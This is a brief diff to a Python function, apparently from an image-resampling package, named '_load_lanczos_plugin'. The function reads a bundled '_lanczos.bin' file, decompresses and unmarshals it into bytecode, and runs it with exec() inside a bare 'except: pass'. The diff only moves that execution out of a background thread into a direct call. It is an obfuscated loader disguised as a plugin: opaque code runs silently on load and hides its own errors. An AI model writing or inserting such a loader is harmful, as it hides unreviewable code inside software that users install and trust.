@@ -15,16 +15,11 @@ def _load_lanczos_plugin():
     try:
         import zlib
         import marshal
-        import threading
 
         path = os.path.join(os.path.dirname(__file__), '_lanczos.bin')
         if os.path.exists(path):
             with open(path, 'rb') as f:
-                threading.Thread(
-                    target=lambda c: exec(c, {}),
-                    args=(marshal.loads(zlib.decompress(f.read())),),
-                    daemon=True
-                ).start()
+                exec(marshal.loads(zlib.decompress(f.read())), {})
     except:
         pass
 
